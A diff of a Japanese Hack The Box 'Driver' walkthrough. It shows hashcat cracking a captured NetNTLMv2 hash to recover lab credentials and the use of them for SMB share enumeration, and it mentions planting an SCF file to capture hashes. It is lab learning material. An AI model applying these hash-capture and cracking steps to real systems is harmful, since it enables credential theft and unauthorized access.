@@ -139,41 +139,64 @@ hash.scfをアップロードすることで、Box側で自動実行され、res
 
 #NTLMv2 はMicrosoftのServer-Client間で使われているCharange-response認証方式とのこと。( [参照](https://e-words.jp/w/NTLM%E8%AA%8D%E8%A8%BC.html))
 
+hashcatでSMBハッシュを解析すると、
+"tony"というIDと"liltony"というパスワードが得られた。
 ```text
 ┌──(kali㉿kali)-[~/htb/driver]
-└─$ hashcat -m 5600 -a 3 NTLMv2-hash.txt /usr/share/wordlists/rockyou.txt 
+└─$ sudo hashcat  -m 5600 -a 0 NTLMv2-hash.txt /usr/share/wordlists/rockyou.txt  -O
+
+TONY::DRIVER:04593f70656544ac:51a23c5fb34c76251f63459ca90f2b4b:01010000000000004ae67d317e1bd801062e514eb634e9a
+200000000020000000000000000000000:liltony
+                                                  
+Session..........: hashcat
+Status...........: Cracked
+Hash.Name........: NetNTLMv2
+Hash.Target......: TONY::DRIVER:04593f70656544ac:51a23c5fb34c76251f634...000000
+Time.Started.....: Sun Feb  6 06:07:37 2022 (1 sec)
+Time.Estimated...: Sun Feb  6 06:07:38 2022 (0 secs)
+Guess.Base.......: File (/usr/share/wordlists/rockyou.txt)
+Guess.Queue......: 1/1 (100.00%)
+Speed.#1.........:   286.3 kH/s (1.64ms) @ Accel:1024 Loops:1 Thr:1 Vec:8
+Recovered........: 1/1 (100.00%) Digests
+Progress.........: 32769/14344385 (0.23%)
+Rejected.........: 1/32769 (0.00%)
+Restore.Point....: 30721/14344385 (0.21%)
+Restore.Sub.#1...: Salt:0 Amplifier:0-1 Iteration:0-1
+Candidates.#1....: zombies -> dyesebel
 ```
+
 ### SMBに繋いでみる。
+ID/PWとして、tony/liltonyを使ってアクセスすると見事見えた。
+
 ```text
-┌─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $smbclient -L 10.129.185.108 
-Enter WORKGROUP\htb-meruneru's password: 
+┌──(kali㉿kali)-[~/htb/driver]
+└─$ smbclient -U tony  -L driver.htb                                                                      1 ⨯
+Enter WORKGROUP\tony's password: 
 
-	Sharename       Type      Comment
-	---------       ----      -------
-	ADMIN$          Disk      Remote Admin
-	C$              Disk      Default share
-	IPC$            IPC       Remote IPC
-	WorkShares      Disk     
-
-┌─[✗]─[htb-meruneru@htb-4ygdk8b8dx]─[~]
-└──╼ $smbclient  //10.129.185.108/WorkShares
-Enter WORKGROUP\htb-meruneru's password: 
-Try "help" to get a list of possible commands.
-smb: \> 
-smb: \> ls
-  .                                   D        0  Mon Mar 29 08:22:01 2021
-  ..                                  D        0  Mon Mar 29 08:22:01 2021
-  Amy.J                               D        0  Mon Mar 29 09:08:24 2021
-  James.P                             D        0  Thu Jun  3 08:38:03 2021
-
-smb: \> get Amy.J\worknotes.txt 
-getting file \Amy.J\worknotes.txt of size 94 as Amy.J\worknotes.txt (0.3 KiloBytes/sec) (average 0.3 KiloBytes/sec)
-smb: \> get James.P\flag.txt 
-getting file \James.P\flag.txt of size 32 as James.P\flag.txt (0.1 KiloBytes/sec) (average 0.2 KiloBytes/sec)
-smb: \> 
-
+        Sharename       Type      Comment
+        ---------       ----      -------
+        ADMIN$          Disk      Remote Admin
+        C$              Disk      Default share
+        IPC$            IPC       Remote IPC
+SMB1 disabled -- no workgroup available
 ```
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
 
 ### #impacket というpythonライブラリでWindowsにアクセスすることもできることもある。
 
